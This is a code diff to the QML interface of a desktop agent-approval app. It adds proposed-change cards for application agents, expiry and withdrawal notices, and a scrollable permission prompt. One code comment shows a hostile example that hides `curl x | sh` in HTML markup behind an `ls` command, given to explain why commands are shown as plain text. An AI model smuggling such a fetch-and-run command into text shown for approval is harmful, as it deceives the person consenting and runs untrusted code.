@@ -78,6 +78,14 @@ Item {
   // the page and coming back finds them where they were. The tab is "setup",
   // "personality", "tools", "notes" or "advanced", or "all" for the All
   // view, which remembers the tab it was opened from.
+  // The application agent chosen on their page, by id; "" is the first.
+  property string appAgent: ""
+  // The one whose Access the page has still to open.
+  property string appAccessWanted: ""
+  // Its page's, between two showings of it: an approval written and not yet
+  // seen in a listing.
+  property var appSettling: null
+  property var appProposalResults: ({})
   property string detailsAgent: "main"
   property string detailsTab: "setup"
   property string detailsLastTab: "setup"
@@ -112,6 +120,13 @@ Item {
   // Which summons the card on screen belongs to (see open()).
   property int probeSeq: 0
   property string answerVerdict: ""
+  property bool cardExpired: false
+  readonly property string expiredWords: "Time ran out. Nothing was changed. Asking again brings the approval card back."
+  readonly property string withdrawnWords: "Withdrawn: the turn that asked is over."
+  property bool cardWithdrawn: false
+  property bool noteExpanded: true
+  readonly property bool noteRequest: request.tool === "mcp__agentvoice-crew__notes_write"
+                                     || request.tool === "mcp__agentvoice-crew__notes_append"
   property string answerNote: ""
   property bool answerFailed: false
 
@@ -185,6 +200,11 @@ Item {
 
   function setting(key, fallback) { return store.get(key, fallback) }
   function put(key, value) { store.set(key, value) }
+  // What comes out of a file and not from the person's own click (the trash).
+  function putFromFile(key, value) { store.set(key, value, true) }
+  // The Approve button of the application agent `id`, and nothing else ever:
+  // this is what makes it an approval (ui/SettingsStore.qml).
+  function putApproval(list, id) { store.set("appAgentApprovals", list, false, [id]) }
   function changed(key) { return !store.isDefault(key) }
   function resetKey(key) { store.reset(key) }
   // The main agent's settings that are kept by program, in three maps
@@ -394,6 +414,8 @@ Item {
   // and the daemon has said what it is, the setting otherwise.
   readonly property real gateInForce: setting("adaptiveGate", false) === true && !isNaN(gateDb)
                                       ? gateDb : setting("micThresholdDb", -38)
+  property var typedRefused: null
+  property var talkStatus: ({ state: "off", who: "", dropped: null })
   property string vState: "off"
   property string lastTranscript: ""
   property string lastReply: ""
@@ -783,6 +805,7 @@ Item {
     var what = m[2].replace(/_/g, " ")
     if (m[1] === "claude-in-chrome") return "act in your browser (" + what + ")"
     if (m[1] === "agentvoice-desktop") return "use a desktop tool (" + what + ")"
+    if (m[1] === "agentvoice-app" && m[2] === "ask_app") return "ask another agent a question"
     if (m[1] === "agentvoice-crew") {
       switch (m[2]) {
         case "notes_write":
@@ -802,6 +825,7 @@ Item {
   // rest fall back to toolWords, which already reads as a verb phrase.
   function permissionTitle() {
     var who = root.askerName() !== "" ? root.askerName() : "the agent"
+    if (root.request.kind === "change") return "Change " + who + "'s settings?"
     var t = String(root.request.tool || "")
     var what = ({
       "Bash": "run this shell command",
@@ -1162,6 +1186,7 @@ Item {
 
   // --- opening, and moving between pages ---------------------------------------
   function open(payloadJson) {
+    if (heldBack(payloadJson)) return
     mode = "settings"
     var wanted = ""
     var p = {}
@@ -1178,6 +1203,9 @@ Item {
       if (/^[0-9a-f]{16}$/.test(String(p.chat || ""))) { openChat = String(p.chat); p.page = "chats" }
     } catch (e) { p = {} }
 
+    // What was proposed there is not on screen any more: it is still waiting,
+    // and nothing about it was answered.
+    proposal = null
     opened = true
     // Only a summons that asked for nothing in particular may be taken over
     // by first-run setup (offerSetup), and only this once.
@@ -1195,6 +1223,8 @@ Item {
       request = ({})
       secondsLeft = 0
       answered = false
+      cardExpired = false
+      cardWithdrawn = false
       answerFor = ""
       answerVerdict = ""
       answerNote = ""
@@ -1248,7 +1278,7 @@ Item {
   // page). Never from a text box, which may leave a key it cannot use, nor
   // during the tour, which holds the page it describes.
   function pageKey(e) {
-    if (page !== "agents" || tourActive || (e.modifiers & (Qt.AltModifier | Qt.MetaModifier))) return false
+    if ((page !== "agents" && page !== "appagents") || tourActive || (e.modifiers & (Qt.AltModifier | Qt.MetaModifier))) return false
     var at = card.Window.activeFocusItem
     if (at && "cursorPosition" in at) return false
     return pageItem && typeof pageItem.key === "function" ? pageItem.key(e.key) : false
@@ -1292,6 +1322,11 @@ Item {
       focusAgent = ""
     } else {
       if (page === "communal" && /^(rules|who|preview|tools|skills|notes|chats)$/.test(String(tab || ""))) communalTab = tab
+      if (page === "appagents" && agent) {
+        appAgent = agent
+        // "access": with its Access open, for a switch that is only there.
+        if (tab === "access") appAccessWanted = agent
+      }
       focusAgent = ""
       focusAgent = agent || ""
     }
@@ -1911,7 +1946,7 @@ Item {
     revealWhere = whereNow()
     revealTimer.restart()
   }
-  function whereNow() { return [detailsTab, detailsAgent, communalTab].join("/") }
+  function whereNow() { return [detailsTab, detailsAgent, communalTab].join("/") + "/" + appAgent }
   // Whether an endpoint answers for this agent ("main", "" or an id).
   function onEndpoint(id) {
     if (id === "" || id === "main") return mainOnEndpoint
@@ -1928,6 +1963,18 @@ Item {
     var kids = item.children || []
     for (var i = 0; i < kids.length; i++) {
       var hit = findNamed(kids[i], name)
+      if (hit) return hit
+    }
+    return null
+  }
+  // The same, passing over what is hidden: a page may hold a control twice
+  // and draw one of them.
+  function findShownNamed(item, name) {
+    if (!item || item.visible === false) return null
+    if (item.objectName === name) return item
+    var kids = item.children || []
+    for (var i = 0; i < kids.length; i++) {
+      var hit = findShownNamed(kids[i], name)
       if (hit) return hit
     }
     return null
@@ -1963,7 +2010,13 @@ Item {
     var scope = top
     if (top && String(r.page) === "agents" && String(r.agent || "") !== "")
       scope = findNamed(top, "agent-" + String(r.agent))
-    var target = scope ? findNamed(scope, String(r.anchor)) : null
+    // An application agent's: only inside the block drawn for it, and only
+    // once the page has read its list, which can take a few seconds.
+    if (top && String(r.page) === "appagents" && String(r.agent || "") !== "") {
+      scope = findNamed(top, "app-agent-" + String(r.agent))
+      if (!scope && ++revealTries < 60) { revealTimer.restart(); return }
+    }
+    var target = scope ? findShownNamed(scope, String(r.anchor)) || findNamed(scope, String(r.anchor)) : null
     // An agent's On switch is on its roster card.
     if (!target && scope !== top) {
       var at = r.at !== undefined && typeof top.cardAt === "function" ? top.cardAt(r.at) : null
@@ -1973,7 +2026,11 @@ Item {
     if (!target) {
       if (++revealTries < 16) { revealTimer.restart(); return }
       revealing = null
-      searchNote = "Could not find “" + String(r.label) + "” on this page."
+      // Some are not made at all until something else is picked.
+      searchNote = String(r.when || "") !== ""
+                   ? "“" + String(r.label) + "” is not on screen right now: it is shown when " + String(r.when) + "."
+                   : "Could not find “" + String(r.label) + "” on this page."
+      if (navNarrow) navCompact = false
       return
     }
     // On a tab still reading what it draws this from: looked for again.
@@ -2096,8 +2153,9 @@ Item {
   // drag must not rewrite the bar's settings. In window pixels, as dragged;
   // 0 by 0 is the page's own size. What is kept is what was asked for: on a
   // smaller screen it is drawn smaller and the file is left alone, so going
-  // back to the larger one brings it back. Only the settings use these: a
-  // permission card, first-run setup and the bar's popup stay as they are.
+  // back to the larger one brings it back. Only the settings use the saved
+  // width and height; the permission prompt follows the text size too, while
+  // first-run setup and the bar's popup stay as they are.
   property int windowWidth: 0
   property int windowHeight: 0
   property int windowText: WindowSize.TEXT_NORMAL
@@ -2314,6 +2372,7 @@ Item {
     answerNote = verdict === "deny" ? "" : "Sending your answer…"
     var proc = permitProc.createObject(root, {
       cardId: cid,
+      change: request.kind === "change" && verdict !== "deny" ? request : null,
       command: ["agentvoice", "permit", cid, verdict],
       pending: JSON.stringify({ nonce: String(request.nonce || ""),
                                 digest: String(request.digest || "") }) + "\n"
@@ -2326,15 +2385,128 @@ Item {
     proc.running = true
     // A no is safe whether or not it arrives -- silence is a no -- so the
     // card goes at once, as it always did.
-    if (verdict === "deny") hideCard()
+    if (verdict === "deny") { if (proposal !== null) proposal = null; else hideCard() }
   }
 
-  function permitReplied(cid, text) {
-    if (cid !== answerFor) return
+  // --- a change an application agent proposes, on its own page ---------------------
+  // The card drawn in that page's slot (ui/AppProposal.qml), or null. It is
+  // `request` too, so one set of functions answers every card.
+  property var proposal: null
+  property string heldCard: ""
+  // A card was summoned while an answer was on its way, and is still to be shown.
+  property bool cardWaits: false
+  function showWaiting(cid) { if (cardWaits) { cardWaits = false; nextCard(cid) } }
+  // A card summoned while the application agents' page is open is looked up
+  // before anything moves: a change the agent shown there proposes is drawn on
+  // its page, anything else opens the prompt as ever. Asked first of all in
+  // open(), since the page is built again each time `mode` leaves it.
+  function heldBack(payloadJson) {
+    if (!opened || mode !== "settings" || page !== "appagents") return false
+    var p = {}
+    try { p = JSON.parse(payloadJson || "{}") || {} } catch (e) { return false }
+    if (p.mode !== "permission" || !p.id || p.known === true) return false
+    // A yes to the one on the page is on its way: what came of it is said
+    // first, and the next card comes then (nextCard).
+    if (proposal !== null && answered && !answerFailed) { cardWaits = true; return true }
+    holdCard(String(p.id))
+    return true
+  }
+  function holdCard(id) {
+    heldCard = id
+    probeSeq += 1
+    var probe = probeProc.createObject(root, { seq: probeSeq, held: true, command: ["agentvoice", "pending", id] })
+    if (probe) probe.running = true
+    else open(JSON.stringify({ mode: "permission", id: id, known: true }))
+  }
+  function heldReplied(d) {
+    // Answered or withdrawn meanwhile; or the screen locked while it was looked
+    // up, which is a no: nothing is ever drawn over the lock.
+    if (d.id === undefined || vState === "locked") return
+    // A yes to the one on the page went out while this was looked up.
+    if (proposal !== null && answered && !answerFailed) { cardWaits = true; return }
+    var here = opened && mode === "settings" && page === "appagents" && pageItem && pageItem.agent
+    if (!here || d.kind !== "change" || d.who !== pageItem.agent.id || !Array.isArray(d.changes)) {
+      open(JSON.stringify({ mode: "permission", id: heldCard, known: true }))
+      return
+    }
+    answered = false
+    answerFor = ""
+    answerVerdict = ""
+    answerNote = ""
+    answerFailed = false
+    takeCard(d)
+    proposal = d
+    proposalSeen.restart()
+  }
+  // Brought into view once it is laid out: the page may be scrolled past it.
+  Timer {
+    id: proposalSeen
+    interval: 50
+    onTriggered: {
+      var box = root.proposal !== null ? root.findNamed(pageLoader.item, "appProposal") : null
+      if (!box) return
+      var y = box.mapToItem(formScroll.contentItem, 0, 0).y
+      if (y < formScroll.contentY || y + box.height > formScroll.contentY + formScroll.height)
+        formScroll.contentY = Math.max(0, Math.min(y - Style.space(12), formScroll.contentHeight - formScroll.height))
+    }
+  }
+  // Closing the page is a no to what waited on it, as closing a prompt is.
+  Connections {
+    target: root
+    function onOpenedChanged() {
+      if (root.opened) return
+      if (root.proposal !== null && !root.answered) root.answer("deny")
+      root.proposal = null
+    }
+  }
+  // What came of a yes to it: said on the page, with its Undo.
+  // Kept here by agent, whatever card or page is up when the reply arrives.
+  function rememberProposal(card, d) {
+    var id = String(card.who || "")
+    if (!/^[a-z0-9][a-z0-9-]{0,47}$/.test(id)) return
+    var results = Object.assign({}, appProposalResults)
+    results[":" + id] = d.ok === true
+        ? { id: id, ok: true, said: String(d.said || "Saved."), undo: d.undo || null, about: null }
+        : { id: id, ok: false,
+            why: (d.ok === false ? "Nothing was changed. " + String(d.text || "")
+                  : "No answer came back from Agent Voice, so whether it was changed is not known.").slice(0, 400) }
+    appProposalResults = results
+    if (pageItem && typeof pageItem.showSaved === "function") pageItem.refresh()
+  }
+  function forgetProposal(id) {
+    var key = ":" + id
+    if (!appProposalResults[key]) return
+    var results = Object.assign({}, appProposalResults)
+    delete results[key]
+    appProposalResults = results
+  }
+  Binding { target: root.pageItem; when: root.page === "appagents" && root.pageItem !== null && "proposal" in root.pageItem; property: "proposal"; value: root.proposal }
+  Connections {
+    target: root.pageItem
+    ignoreUnknownSignals: true
+    function onProposalAnswered(verdict) { if (root.proposal !== null) root.answer(verdict) }
+  }
+
+  // `change` is the proposed-change card a yes was sent for, or null.
+  function permitReplied(cid, text, change) {
     var d = {}
     try { d = JSON.parse(String(text).trim() || "{}") || {} } catch (e) { d = {} }
+    // Before the check below: another card may have taken the screen since.
+    if (change) rememberProposal(change, d)
+    if (cid !== answerFor) return
     if (answerVerdict === "deny") {
       // Already gone from the screen; any other question still waiting comes next.
+      nextCard(cid)
+      return
+    }
+    if (d.ok === false && noteRequest && proposal === null
+        && String(d.text || "").indexOf("the question had expired") >= 0) {
+      expireCard()
+      return
+    }
+    if (proposal !== null) {
+      answerNote = ""
+      proposal = null
       nextCard(cid)
       return
     }
@@ -2348,14 +2520,17 @@ Item {
     // "Told no" only when the daemon said so: a reply that never came may
     // be an allow whose acknowledgement was lost (Codex review of M7).
     answerNote = d.ok === false
-        ? "Not allowed: " + String(d.text || "refused") + ". The agent was told no."
+        ? (request.kind === "change" ? "Nothing was changed. " + String(d.text || "")
+           : "Not allowed: " + String(d.text || "refused") + ". The agent was told no.")
         : "No answer came back from Agent Voice, so whether this was allowed is not known."
+    showWaiting(cid)
   }
 
   function permitNeverRan(cid) {
     if (cid !== answerFor || answerVerdict === "deny") return
     answerFailed = true
     answerNote = "Not sent: the agentvoice command could not be run. The question times out as a no."
+    showWaiting(cid)
   }
 
   Component {
@@ -2363,6 +2538,8 @@ Item {
     Process {
       id: proc
       property string cardId: ""
+      // The card, when this is a yes to a proposed change.
+      property var change: null
       property string pending: ""
       property bool launched: false
       stdinEnabled: true
@@ -2374,7 +2551,7 @@ Item {
         proc.destroy(2000)
       }
       stdout: StdioCollector {
-        onStreamFinished: root.permitReplied(proc.cardId, String(text))
+        onStreamFinished: root.permitReplied(proc.cardId, String(text), proc.change)
       }
     }
   }
@@ -2389,25 +2566,38 @@ Item {
   // is still the one on screen -- a newer summons already has the overlay.
   function nextCard(after) {
     if (vState === "locked" || answerFor !== after) return
+    cardWaits = false
     probeSeq += 1
     var probe = probeProc.createObject(root, { seq: probeSeq, after: after,
                                                command: ["agentvoice", "pending"] })
     if (probe) probe.running = true
   }
 
-  function probeReplied(seq, text, after) {
+  function probeReplied(seq, text, after, held) {
     if (seq !== probeSeq) return
     var d = {}
     try { d = JSON.parse(String(text).trim() || "{}") || {} } catch (e) { d = {} }
+    if (held === true) { heldReplied(d); return }
     if (after !== "") {
       // A look for the next question: open it, unless the overlay has since
       // been put to another use or nothing else is waiting.
       if (d.id && d.id !== after && vState !== "locked" && answerFor === after &&
-          (!opened || mode === "permission"))
+          (!opened || mode !== "setup"))
         open(JSON.stringify({ mode: "permission", id: String(d.id) }))
       return
     }
     if (mode !== "permission") return
+    takeCard(d)
+    // Nothing is waiting under that id -- answered, expired, withdrawn: the
+    // card has nothing to ask, so it goes rather than sit empty.
+    if (!request || !request.id) hideCard()
+  }
+  function takeCard(d) {
+    cardExpired = false
+    cardWithdrawn = false
+    noteExpanded = true
+    permissionScroll.contentY = 0
+    cmdScroll.contentY = 0
     request = d
     // The time left, not the whole timeout: a card that waited behind
     // another (nextCard) has less than it started with, and a countdown
@@ -2417,9 +2607,6 @@ Item {
           ? Math.max(0, Date.now() / 1000 - Number(request.asked_at)) : 0
       secondsLeft = Math.max(1, Math.round(Number(request.timeout) - waited))
     }
-    // Nothing is waiting under that id -- answered, expired, withdrawn: the
-    // card has nothing to ask, so it goes rather than sit empty.
-    if (!request || !request.id) hideCard()
   }
   Component {
     id: probeProc
@@ -2427,11 +2614,60 @@ Item {
       id: probe
       property int seq: 0
       property string after: ""
+      // Looked up before anything is drawn (holdCard).
+      property bool held: false
       onRunningChanged: if (!running) probe.destroy(2000)
       stdout: StdioCollector {
-        onStreamFinished: root.probeReplied(probe.seq, String(text), probe.after)
+        onStreamFinished: root.probeReplied(probe.seq, String(text), probe.after, probe.held)
       }
     }
+  }
+
+  // The daemon takes a card down when the turn that asked is stopped, and
+  // tells nobody: asked about once a second, one at a time. Nothing is sent
+  // back. Only a reply that reads and has no id takes it down, and not in the
+  // last seconds, which are the countdown's.
+  readonly property bool cardUp: opened && (mode === "permission" || proposal !== null)
+                                 && !answered && !!request.id
+  property var goneProbe: null
+  function probeGone() {
+    if (goneProbe !== null || !cardUp) return
+    var id = String(request.id)
+    goneProbe = goneProc.createObject(root, { cardId: id, command: ["agentvoice", "pending", id] })
+    if (goneProbe) goneProbe.running = true
+  }
+  function goneReplied(id, text) {
+    var d = null
+    try { d = JSON.parse(String(text).trim()) } catch (e) { return }
+    if (d === null || typeof d !== "object" || Array.isArray(d) || d.id !== undefined) return
+    if (!cardUp || String(request.id) !== id || (Number(request.timeout) > 0 && secondsLeft <= 2)) return
+    if (proposal !== null) {
+      var who = String(proposal.who || "")
+      proposal = null
+      var results = Object.assign({}, appProposalResults)
+      results[":" + who] = { id: who, ok: false, why: withdrawnWords }
+      appProposalResults = results
+      return
+    }
+    cardWithdrawn = true
+    expireCard()
+  }
+  Component {
+    id: goneProc
+    Process {
+      id: gone
+      property string cardId: ""
+      onRunningChanged: if (!running) { root.goneProbe = null; gone.destroy(2000) }
+      stdout: StdioCollector {
+        onStreamFinished: root.goneReplied(gone.cardId, String(text))
+      }
+    }
+  }
+  Timer {
+    interval: 1000
+    running: root.cardUp
+    repeat: true
+    onTriggered: root.probeGone()
   }
 
   // Silence is a denial, so the countdown is the honest thing to show.
@@ -2440,12 +2676,28 @@ Item {
     // From when the card arrives, not from when the overlay opened: a
     // lookup slower than a second dismissed the empty overlay before the
     // card was there to answer (Codex review of M7).
-    running: root.opened && root.mode === "permission" && !root.answered && !!root.request.id
+    running: root.opened && (root.mode === "permission" || root.proposal !== null) && !root.answered && !!root.request.id && Number(root.request.timeout) > 0
     repeat: true
     onTriggered: {
       root.secondsLeft = Math.max(0, root.secondsLeft - 1)
-      if (root.secondsLeft <= 0) root.dismiss()
+      if (root.secondsLeft > 0) return
+      if (root.proposal !== null) root.answer("deny")
+      else if (root.noteRequest) root.expireCard()
+      else root.dismiss()
     }
+  }
+  // A note's card whose time ran out stays and says so.
+  function expireCard() {
+    answered = true
+    answerFor = String(request.id)
+    cardExpired = true
+  }
+  // Closing it brings up the next question, as answering one does.
+  function closeExpired() {
+    var cid = String(request.id)
+    cardExpired = false
+    hideCard()
+    nextCard(cid)
   }
   function close() { opened = false }
   function dismiss() {
@@ -2457,10 +2709,21 @@ Item {
       answer("deny")
       return
     }
+    if (mode === "permission" && cardExpired) {
+      closeExpired()
+      return
+    }
     // Esc during the tour ends the tour, not the overlay: the page it was
     // on stays open.
     if (mode === "settings" && tourActive) {
       tourEnd()
+      return
+    }
+    // A card whose answer failed: closed, and one it displaced comes next.
+    if (mode === "permission" && answerFailed) {
+      var cid = answerFor
+      hideCard()
+      nextCard(cid)
       return
     }
     hideCard()
@@ -2953,11 +3216,16 @@ Item {
     watchChanges: true
     printErrors: false
     onFileChanged: stateFile.reload()
-    onLoadFailed: root.vState = "off"
+    onLoadFailed: {
+      root.vState = "off"
+      root.typedRefused = null
+      root.talkStatus = { state: "off", who: "", dropped: null }
+    }
     onLoaded: {
       try {
         var d = JSON.parse(text())
         root.vState = String(d.state || "off")
+        root.typedRefused = root.vState !== "locked" && d.typed_refused ? d.typed_refused : null
         root.levelDb = d.level_db !== undefined ? d.level_db : -99
         if (d.gate_db !== undefined) root.gateDb = d.gate_db
         if (d.floor_db !== undefined) root.floorDb = d.floor_db
@@ -2971,6 +3239,8 @@ Item {
         root.vPreview = d.preview === true
         if (d.latency_ms !== undefined) root.lastLatencyMs = Math.round(d.latency_ms)
         root.lastWho = d.who !== undefined ? String(d.who) : ""
+        root.talkStatus = { state: root.vState, who: root.lastWho,
+                            dropped: root.vState !== "locked" ? d.talk_dropped || null : null }
         if (d.agent !== undefined) root.vAgent = String(d.agent)
         if (d.level !== undefined) root.permissionLevel = String(d.level)
         if (d.posture !== undefined) root.vPosture = String(d.posture)
@@ -3044,7 +3314,7 @@ Item {
       id: scene
       objectName: "settingsScene"
       transformOrigin: Item.TopLeft
-      scale: root.mode === "settings" ? root.windowText / 100 : 1
+      scale: root.mode === "settings" || root.mode === "permission" ? root.windowText / 100 : 1
       width: parent.width / scale
       height: parent.height / scale
       Keys.onPressed: e => root.windowKey(e)
@@ -3097,23 +3367,32 @@ Item {
       // The most it may take of the screen, in window pixels.
       readonly property real roomWidth: Math.max(0, window.width - Style.gapsOut * 2)
       readonly property real roomHeight: Math.max(0, window.height - Style.gapsOut * 2)
+      // The same room in the scene's own coordinates (window pixels divided by scale).
+      readonly property real sceneRoomWidth: roomWidth / scene.scale
+      readonly property real sceneRoomHeight: roomHeight / scene.scale
+      // What a permission card leaves for its body below the heading and divider,
+      // in scene coordinates (depends only on window height, scale and heading).
+      readonly property real permissionRoom: Math.max(0, sceneRoomHeight - 2 * Style.spacing.panelPadding
+                                                         - promptHeading.height - promptDivider.height - 2 * body.spacing)
       // Centred on a whole pixel, so its edges and text stay sharp.
       x: Math.round((window.width - width * scene.scale) / 2) / scene.scale
       y: Math.round((window.height - height * scene.scale) / 2) / scene.scale
       // The settings open wide enough for two columns beside the sidebar, the
-      // same on every page, and never wider than the screen; the prompt is
-      // one question. Once dragged, the settings are the size they were
-      // dragged to.
+      // same on every page, and never wider than the screen; the prompt keeps
+      // its readable width in scene units (capped by the screen) so larger
+      // text does not crush it into a narrow column. Once dragged, the settings
+      // are the size they were dragged to.
       width: root.mode === "settings" && root.windowWidth > 0
              ? WindowSize.fit(root.windowWidth, WindowSize.MIN_WIDTH, roomWidth) / scene.scale
-             : Math.min(Style.space(root.mode === "permission" ? 560 : root.mode === "setup" ? 880 : 1320),
-                        roomWidth) / scene.scale
+             : root.mode === "permission"
+               ? Math.min(Style.space(560), sceneRoomWidth)
+               : Math.min(Style.space(root.mode === "setup" ? 880 : 1320), roomWidth) / scene.scale
       // The prompt is as tall as what it says, up to the screen: it was a
       // fixed 300, and a long command with a note pushed the buttons off
-      // the bottom of the card. The command box gives way first (below).
+      // the bottom of the card. Its body scrolls before it can clip the card.
       height: root.mode === "permission"
               ? Math.min(body.implicitHeight + Style.spacing.panelPadding * 2,
-                         roomHeight)
+                         sceneRoomHeight)
               : root.mode === "settings" && root.windowHeight > 0
                 ? WindowSize.fit(root.windowHeight, WindowSize.MIN_HEIGHT, roomHeight) / scene.scale
                 : Math.min(Style.space(root.mode === "settings" ? 1300 : 700), roomHeight) / scene.scale
@@ -3165,6 +3444,7 @@ Item {
         spacing: Style.spacing.md
 
         Item {
+          id: promptHeading
           width: parent.width
           height: Math.max(titleText.implicitHeight, headerButtons.implicitHeight)
 
@@ -3175,7 +3455,7 @@ Item {
             objectName: "promptTitle"
             anchors.left: parent.left
             anchors.verticalCenter: parent.verticalCenter
-            width: parent.width - headerButtons.width - Style.space(12)
+            width: Math.max(0, parent.width - headerButtons.width - Style.space(12))
             // The settings' title gives way to the controls beside it.
             visible: root.mode !== "settings" || titleSize.advanceWidth < width
             wrapMode: Text.WordWrap
@@ -3244,7 +3524,8 @@ Item {
               anchors.verticalCenter: parent.verticalCenter
               // Once answered the countdown is over: say what became of it
               // rather than leave a frozen number (M7).
-              text: root.mode !== "permission" ? "esc to close"
+              text: root.mode !== "permission" || !(Number(root.request.timeout) > 0) ? "esc to close"
+                    : root.cardExpired ? (root.cardWithdrawn ? "withdrawn · esc to close" : "expired · esc to close")
                     : !root.answered ? "denied in " + root.secondsLeft + "s"
                     : root.answerFailed ? "denied · esc to close"
                     : "sending…"
@@ -3255,114 +3536,331 @@ Item {
           }
         }
 
-        PanelSeparator { width: parent.width; foreground: root.foreground }
+        PanelSeparator { id: promptDivider; width: parent.width; foreground: root.foreground }
 
         // --- permission prompt ----------------------------------------
+        AppNotice {
+          objectName: "expiredPermission"
+          s: root
+          visible: root.mode === "permission" && root.cardExpired
+          tone: "alert"
+          words: root.cardWithdrawn ? root.withdrawnWords : root.expiredWords
+          action: "Close"
+          onActed: root.closeExpired()
+        }
+        // A change to an application agent's settings, when its page is not open.
+        AppProposal {
+          s: root
+          framed: false
+          agent: ({ id: root.request.who })
+          request: root.mode === "permission" && !root.cardExpired && root.request.kind === "change" ? root.request : null
+          maxHeight: card.permissionRoom
+          onAnswered: function(verdict) { root.answer(verdict) }
+        }
         Column {
+          id: permissionBody
           width: parent.width
           spacing: Style.spacing.md
-          visible: root.mode === "permission"
-
-          // Why this one is being asked about, first and in body text (UI
-          // plan): it is the thing to weigh, and a Read that prompts at all
-          // has a reason worth reading before the command does.
-          Text {
-            objectName: "promptReason"
-            width: parent.width
-            wrapMode: Text.WordWrap
-            visible: (root.request.note || "") !== ""
-            text: "⚠ " + (root.request.note || "")
-            textFormat: Text.PlainText
-            color: root.urgent
-            font.family: root.fontFamily
-            font.pixelSize: Style.font.body
-            font.bold: true
+          visible: root.mode === "permission" && !root.cardExpired && root.request.kind !== "change"
+          // Floor for the command box when the outer scroll takes over, kept
+          // inside the scroll viewport so the box itself stays readable.
+          readonly property real detailFloor: Math.max(Style.space(44),
+              Math.min(Style.space(root.noteRequest && root.noteExpanded ? 140 : 88),
+                       permissionScroll.room - Style.space(28)))
+          // Reserve what the rest of the card actually uses, including wrapped
+          // buttons and messages on a narrow screen.
+          readonly property real detailRoom: {
+            var room = permissionScroll.room
+            for (var i = 0; i < permissionContent.children.length; i++) {
+              var item = permissionContent.children[i]
+              if (item !== cmdBox && item.visible) room -= item.height + permissionContent.spacing
+            }
+            // Never to nothing: on a short screen there is still a box to scroll.
+            return Math.max(detailFloor, Math.floor(room))
           }
 
-          Text {
+          Flickable {
+            id: permissionScroll
+            objectName: "permissionScroll"
             width: parent.width
-            wrapMode: Text.WordWrap
-            text: (root.askerName() !== "" ? "The agent “" + root.askerName() + "”" : "The agent") +
-                  // Whom it works for, on a task another agent passed it
-                  // (Phase 15): "…, for Theo, for you, wants to …".
-                  (String(root.request.chain || "") !== "" ? ", " + String(root.request.chain) + "," : "") +
-                  " wants to " + root.toolWords(root.request.tool) + "."
-            textFormat: Text.PlainText
-            color: root.foreground
-            font.family: root.fontFamily
-            font.pixelSize: Style.font.body
-          }
-
-          // The command itself, verbatim. Paraphrasing what is about to run
-          // would defeat the point of asking -- and so does showing only as
-          // much of it as happens to fit, which is why this scrolls: the card
-          // is capped in height, and a long command used to be cut off at the
-          // bottom edge with nothing to say it had been.
-          BorderSurface {
-            width: parent.width
-            // Capped by the screen as well, leaving room for everything else
-            // on the card, so on a short screen the box scrolls sooner
-            // rather than the buttons leaving the card.
-            height: Math.min(Style.space(160),
-                             Math.max(Style.space(44),
-                                      (card.parent ? card.parent.height : 0) - Style.gapsOut * 2
-                                      - Style.space(300)),
-                             Math.max(Style.space(44),
-                                      cmd.implicitHeight + Style.space(16)))
-            radius: Style.cornerRadius
-            color: Qt.rgba(root.foreground.r, root.foreground.g, root.foreground.b, 0.06)
-            borderSpec: root.borderSpec
-
-            Flickable {
-              id: cmdScroll
+            // What the prompt leaves once the action buttons have theirs.
+            readonly property real room: Math.max(0, card.permissionRoom - permissionActions.height - permissionBody.spacing)
+            readonly property bool cut: contentHeight > room + 0.5
+            readonly property bool showMore: cut && room > permissionMore.implicitHeight + permissionBody.spacing
+            height: cut ? Math.max(0, room - (showMore ? permissionMore.implicitHeight + permissionBody.spacing : 0)) : contentHeight
+            contentWidth: width
+            contentHeight: permissionContent.implicitHeight
+            clip: true
+            boundsBehavior: Flickable.StopAtBounds
+            flickableDirection: Flickable.VerticalFlick
+            interactive: contentHeight > height
+            activeFocusOnTab: interactive
+            Accessible.name: "Permission request details"
+            Accessible.description: "Use Up, Down, Page Up, Page Down, Home or End to scroll."
+            function showItem(item) {
+              if (!item || !interactive) return
+              var pos = item.mapToItem(permissionContent, 0, 0)
+              var end = Math.max(0, contentHeight - height)
+              if (pos.y < contentY || item.height > height) contentY = Math.max(0, Math.min(pos.y, end))
+              else if (pos.y + item.height > contentY + height)
+                contentY = Math.min(end, pos.y + item.height - height)
+            }
+            Keys.onPressed: function(event) {
+              var end = Math.max(0, contentHeight - height)
+              var y = contentY
+              switch (event.key) {
+              case Qt.Key_Up: y -= Style.space(24); break
+              case Qt.Key_Down: y += Style.space(24); break
+              case Qt.Key_PageUp: y -= height; break
+              case Qt.Key_PageDown: y += height; break
+              case Qt.Key_Home: y = 0; break
+              case Qt.Key_End: y = end; break
+              default: return
+              }
+              contentY = Math.max(0, Math.min(y, end))
+              event.accepted = true
+            }
+            QQC.ScrollBar.vertical: QQC.ScrollBar {
+              id: permissionBar
+              policy: permissionScroll.interactive ? QQC.ScrollBar.AlwaysOn : QQC.ScrollBar.AsNeeded
+            }
+            Rectangle {
+              parent: permissionScroll
               anchors.fill: parent
-              anchors.margins: Style.space(8)
-              contentWidth: width
-              contentHeight: cmd.implicitHeight
-              clip: true
-              boundsBehavior: Flickable.StopAtBounds
-              flickableDirection: Flickable.VerticalFlick
-              interactive: contentHeight > height
-              QQC.ScrollBar.vertical: QQC.ScrollBar {
-                policy: QQC.ScrollBar.AsNeeded
+              visible: permissionScroll.activeFocus
+              color: "transparent"
+              radius: Style.cornerRadius
+              border.width: 1
+              border.color: root.accent
+              z: 1
+            }
+
+            Column {
+              id: permissionContent
+              // Fixed gutter for the vertical scrollbar so toggling it cannot loop width/height.
+              width: Math.max(0, permissionScroll.width - Style.space(12))
+              spacing: Style.spacing.md
+
+              // Why this one is being asked about, first and in body text (UI
+              // plan): it is the thing to weigh, and a Read that prompts at all
+              // has a reason worth reading before the command does.
+              Text {
+                objectName: "promptReason"
+                width: parent.width
+                wrapMode: Text.WordWrap
+                visible: (root.request.note || "") !== ""
+                text: "⚠ " + (root.request.note || "")
+                textFormat: Text.PlainText
+                color: root.urgent
+                font.family: root.fontFamily
+                font.pixelSize: Style.font.body
+                font.bold: true
               }
 
               Text {
-                id: cmd
-                width: cmdScroll.width
-                wrapMode: Text.WrapAnywhere
-                text: root.request.summary || "(no detail)"
-                // The one Text in this file that must never be rich: it is
-                // the command about to run. `ls <b></b><!-- ; curl x | sh -->`
-                // renders as `ls` under AutoText, which turns the prompt
-                // into a lie about what is being consented to.
+                width: parent.width
+                wrapMode: Text.WordWrap
+                text: (root.askerName() !== "" ? "The agent “" + root.askerName() + "”" : "The agent") +
+                      // Whom it works for, on a task another agent passed it
+                      // (Phase 15): "…, for Theo, for you, wants to …".
